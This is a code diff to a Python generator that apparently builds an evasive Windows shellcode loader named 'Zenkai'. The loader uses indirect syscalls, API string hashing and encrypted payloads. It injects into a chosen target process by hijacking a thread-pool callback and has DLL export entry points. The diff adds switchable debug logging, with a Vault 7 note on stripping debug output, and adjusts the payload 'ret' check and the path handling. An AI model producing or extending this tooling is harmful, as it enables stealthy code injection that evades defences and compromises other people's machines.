@@ -239,6 +239,52 @@ def gen_config_h(args):
     )
 
 
+def gen_dbgmacros_h(debug):
+    if not debug:
+        return (
+            "#ifndef DEBUG_MACROS_H\n"
+            "#define DEBUG_MACROS_H\n"
+            "\n"
+            "// Debug output is compiled out (Vault 7: strip debug output).\n"
+            "#define DBG(...) ((void)0)\n"
+            "\n"
+            "#endif\n"
+        )
+    return (
+        "#ifndef DEBUG_MACROS_H\n"
+        "#define DEBUG_MACROS_H\n"
+        "\n"
+        "#include <windows.h>\n"
+        "\n"
+        "void DbgWrite(const char* pszFile, int nLine, const char* pszFmt, ...);\n"
+        "#define DBG(...) DbgWrite(__FILE__, __LINE__, __VA_ARGS__)\n"
+        "\n"
+        "#endif\n"
+    )
+
+
+def gen_debug_c():
+    return (
+        '#include <stdio.h>\n'
+        '#include <stdarg.h>\n'
+        '#include <windows.h>\n'
+        '\n'
+        'void DbgWrite(const char* pszFile, int nLine, const char* pszFmt, ...)\n'
+        '{\n'
+        '    char szBuf[2048];\n'
+        '    va_list ap;\n'
+        '    va_start(ap, pszFmt);\n'
+        '    vsnprintf(szBuf, sizeof(szBuf), pszFmt, ap);\n'
+        '    va_end(ap);\n'
+        '    FILE* fp;\n'
+        '    OutputDebugStringA(szBuf);\n'
+        '    fprintf(stderr, "[%s:%d] %s\\n", pszFile, nLine, szBuf);\n'
+        '    fp = fopen("C:\\\\zenkai_debug.log", "a");\n'
+        '    if (fp) { fprintf(fp, "[%s:%d] %s\\n", pszFile, nLine, szBuf); fclose(fp); }\n'
+        '}\n'
+    )
+
+
 def gen_dll_main_c(exports):
     names = "\n".join(
         '__declspec(dllexport) void CALLBACK %s(HWND hwnd, HINSTANCE hinst, LPSTR lpszCmdLine, int nCmdShow)\n'
@@ -276,23 +322,30 @@ def gen_dll_main_c(exports):
         '        if (wszTmp[i] == L\'.\') { iDot = i; break; }\n'
         '    }\n'
         '    if (iDot > 0) wszTmp[iDot] = L\'\\0\';\n'
-        '    swprintf(pwszOut, sOutChars, L"%s.exe", wszTmp);\n'
+        '    wcscpy(pwszOut, wszTmp);\n'
+        '    wcscat(pwszOut, L".exe");\n'
         '}\n'
         '\n'
         'static void ZenkaiRunPipeline(void)\n'
         '{\n'
-        '    WCHAR  wszDllPath[MAX_PATH]   = { 0 };\n'
-        '    WCHAR  wszExePath[MAX_PATH]   = { 0 };\n'
+        '    WCHAR  wszDllPath[MAX_PATH]    = { 0 };\n'
+        '    DBG("[+] dll export called");\n'
+
+        '    WCHAR  wszExePath[MAX_PATH]    = { 0 };\n'
         '    WCHAR  wszNtPath[MAX_PATH + 4] = { 0 };\n'
         '    WCHAR* argv[1] = { L"zenkai" };\n'
         '\n'
-        '    if (!GetModuleInfoFromHandle(g_hSelfModule, NULL, wszDllPath))\n'
+        '    if (!ZenkaiGetModulePath(g_hSelfModule, wszDllPath, MAX_PATH))\n'
         '        return;\n'
         '\n'
-        '    DeriveExePath(wszDllPath, wszExePath, MAX_PATH);\n'
-        '    swprintf(wszNtPath, MAX_PATH + 4, L"\\\\??\\\\%s", wszExePath);\n'
+        '    DBG("[+] dll module path: %ws", wszDllPath);\n'
         '\n'
-        '    (VOID)PipelineEntry(1, argv, wszNtPath, wszExePath);\n'
+        '    DeriveExePath(wszDllPath, wszExePath, MAX_PATH);\n'
+        '    wszNtPath[0] = L\'\\\\\'; wszNtPath[1] = L\'?\'; wszNtPath[2] = L\'?\'; wszNtPath[3] = L\'\\\\\';\n'
+        '    wcscpy(wszNtPath + 4, wszExePath);\n'
+        '    DBG("[+] dll native exe path: %ws", wszNtPath);\n'
+        '\n'
+        '    (VOID)PipelineEntry(1, argv, wszNtPath, wszNtPath);\n'
         '}\n'
         '\n'
         + names +
@@ -302,7 +355,7 @@ def gen_dll_main_c(exports):
 
 # Files that are copied verbatim from the template (everything except the
 # ones the generator overwrites).
-GENERATED_FILES = {"payload.c", "config.h", "dll_main.c"}
+GENERATED_FILES = {"payload.c", "config.h", "dll_main.c", "DbgMacros.h"}
 
 SRC_FILES = [
     "ApiStringHashing.c", "Crypto.c", "Helpers.c", "IndirectSyscalling.c",
@@ -314,7 +367,8 @@ ASM_FILES = ["syscalls.S", "gadgets.S"]
 
 def run_gcc(args, out_dir):
     cc = os.environ.get("CROSS", "x86_64-w64-mingw32-gcc")
-    src = " ".join(SRC_FILES)
+    src_files = SRC_FILES + (["debug.c"] if args.debug else [])
+    src = " ".join(src_files)
     asm = " ".join(ASM_FILES)
     cflags = "-I. -m64 -O1 -s -mrdrnd -DNDEBUG -DUNICODE -D_UNICODE -Wall"
     src_dir = os.path.join(out_dir, "src")
@@ -385,9 +439,11 @@ def warn_payload_epilogue(data):
     """The TP_DIRECT.Callback hijack runs the payload in the target's pool
     worker thread. The payload must return cleanly (ret) or the target's
     worker thread dies; a payload that calls ExitProcess kills the target."""
-    tail = data.rstrip(b"\x00")[-4:]
-    if not tail.endswith((b"\xc3", b"\xc2")):
-        print("[!] warning: payload does not end with 'ret'. The thread-pool hijack "
+    # The very end is usually a string ("calc.exe\0"), so scan the last 64
+    # bytes of the code for a 'ret' (0xC3) or 'ret imm16' (0xC2).
+    tail = data[-64:]
+    if 0xC3 not in tail and 0xC2 not in tail:
+        print("[!] warning: payload has no 'ret' near its end. The thread-pool hijack "
               "runs the payload in the target's pool worker thread and needs a clean "
               "return to keep the target alive. Payloads that call ExitProcess/"
               "ExitThread (e.g. the sektor7 calc.bin) will kill the target process/"
@@ -441,6 +497,8 @@ def main(argv=None):
                         help="mitigation policy on spawned children (default: on)")
     parser.add_argument("--target", default="auto", metavar="auto|PID|NAME",
                         help="injection target: auto, a PID, or a process name (default: auto)")
+    parser.add_argument("--debug", action="store_true",
+                        help="enable verbose DBG output (console + OutputDebugString)")
 
     args = parser.parse_args(argv)
     args.hardened_children = (args.hardened_children == "on")
@@ -480,6 +538,9 @@ def main(argv=None):
         gen_payload_c(blob, key_material, args.section))
     open(os.path.join(out_src, "config.h"), "w").write(gen_config_h(args))
     open(os.path.join(out_src, "dll_main.c"), "w").write(gen_dll_main_c(args.exports))
+    open(os.path.join(out_src, "DbgMacros.h"), "w").write(gen_dbgmacros_h(args.debug))
+    if args.debug:
+        open(os.path.join(out_src, "debug.c"), "w").write(gen_debug_c())
 
     # build.sh + license for the teacher to rebuild manually if desired.
     shutil.copy2(os.path.join(os.path.dirname(os.path.abspath(__file__)),
